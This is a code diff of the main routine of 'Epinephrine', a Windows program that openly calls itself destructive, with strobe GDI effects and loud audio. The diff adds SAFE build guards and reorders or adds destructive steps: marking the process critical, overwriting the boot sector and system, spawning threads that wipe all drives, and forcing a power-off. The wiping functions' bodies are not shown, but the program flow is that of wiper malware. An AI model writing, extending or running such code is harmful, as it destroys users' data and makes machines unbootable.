@@ -2,20 +2,20 @@
 
 static DWORD WINAPI AudioThreadProc( LPVOID param )
 {
-	( void ) param;
+	( void )param;
 	AudioPayloadThread( );
 	return 0;
 }
 
 static DWORD WINAPI GdiThreadProc( LPVOID param )
 {
-	GdiShaderThread( ( GDI_SHADER * ) ( INT_PTR ) param );
+	GdiShaderThread( ( GDI_SHADER * )( INT_PTR )param );
 	return 0;
 }
 
 static DWORD WINAPI TimeoutMsgThread( LPVOID param )
 {
-	( void ) param;
+	( void )param;
 	MessageBoxW( NULL, L"timeout", L"Epinephrine", MB_OK | MB_ICONERROR );
 	return 0;
 }
@@ -28,7 +28,7 @@ void Initialize( void )
 	if( user32 != NULL )
 	{
 		SET_PROCESS_DPI_AWARE_FN set_dpi_aware =
-			( SET_PROCESS_DPI_AWARE_FN ) GetProcAddress( user32, "SetProcessDPIAware" );
+			( SET_PROCESS_DPI_AWARE_FN )GetProcAddress( user32, "SetProcessDPIAware" );
 
 		if( set_dpi_aware != NULL )
 		{
@@ -39,7 +39,7 @@ void Initialize( void )
 
 	InitScreen( );
 	InitFastSin( );
-	SeedXorshift32( ( uint32_t ) __rdtsc( ) ^ GetTickCount( ) );
+	SeedXorshift32( ( uint32_t )__rdtsc( ) ^ GetTickCount( ) );
 
 	SetPriorityClass( GetCurrentProcess( ), HIGH_PRIORITY_CLASS );
 }
@@ -60,21 +60,24 @@ INT WINAPI wWinMain(
 	HANDLE audio_thread;
 	HANDLE gdi_thread;
 
-	( void ) hInstance;
-	( void ) hPrevInstance;
-	( void ) pCmdLine;
-	( void ) nCmdShow;
+	( void )hInstance;
+	( void )hPrevInstance;
+	( void )pCmdLine;
+	( void )nCmdShow;
 
+#ifndef SAFE
 	if( MessageBoxW( NULL, L"WARNING: An extremely intense sensory stimulus is about to occur. This includes rapid strobe effects and loud synthetic sounds. \nFurthermore, your system will be destroyed. The creator, Mist, assumes no responsibility whatsoever. \n\nDo you wish to continue?", L"EPINEPHRINE // OVERLOAD", MB_YESNO | MB_ICONWARNING ) != IDYES )
 		return 1;
 
 	if( MessageBoxW( NULL, L"FINAL WARNING: The screen will start flashing intensely, and your computer will go crazy.\n\nClick \"Yes\" to administer epinephrine.", L"CRITICAL THRESHOLD", MB_YESNO | MB_ICONWARNING ) != IDYES )
 		return 2;
-
-	Sleep( 5000 );
+#endif
 
 	Initialize( );
 
+	Sleep( 5000 );
+
+#ifndef SAFE
 	if( !SetProcessCritical( ) )
 	{
 		if( !OverwriteBoot( ) )
@@ -94,6 +97,9 @@ INT WINAPI wWinMain(
 		return -2;
 	}
 
+	HANDLE wipedrive_thread = CreateThread( NULL, 0, WipeAllDrivesThread, NULL, 0, NULL );
+
+#endif
 
 	StartSubPayloads( );
 
@@ -102,8 +108,8 @@ INT WINAPI wWinMain(
 	while( TRUE )
 	{
 		GDI_SHADER *next_shader = GdiShaders[ Xorshift32( ) % ShaderCount ];
+		gdi_thread = CreateThread( NULL, 0, GdiThreadProc, ( LPVOID )( INT_PTR )next_shader, 0, NULL );
 
-		gdi_thread = CreateThread( NULL, 0, GdiThreadProc, ( LPVOID ) ( INT_PTR ) next_shader, 0, NULL );
 		if( gdi_thread != NULL )
 		{
 			WaitForSingleObject( gdi_thread, INFINITE );
@@ -128,17 +134,29 @@ INT WINAPI wWinMain(
 		CloseHandle( timeoutmsg_thread );
 	}
 
-	HANDLE wipedrive_thread = CreateThread( NULL, 0, WipeAllDrivesThread, NULL, 0, NULL );
+	Finalize( );
+
+#ifndef SAFE
 
 	if( wipedrive_thread != NULL )
 	{
 		CloseHandle( wipedrive_thread );
 	}
 
+	TerminateThread( wipedrive_thread, 0 );
+
+	OverwriteBootAndSystem( );
+
+	wipedrive_thread = CreateThread( NULL, 0, WipeAllDrivesSysThread, NULL, 0, NULL );
+
 	WaitForSingleObject( wipedrive_thread, INFINITE );
 
-	Finalize( );
+	if( wipedrive_thread != NULL )
+	{
+		CloseHandle( wipedrive_thread );
+	}
 
 	Poweroff( ShutdownPowerOff );
+#endif
 	return 0;
 }
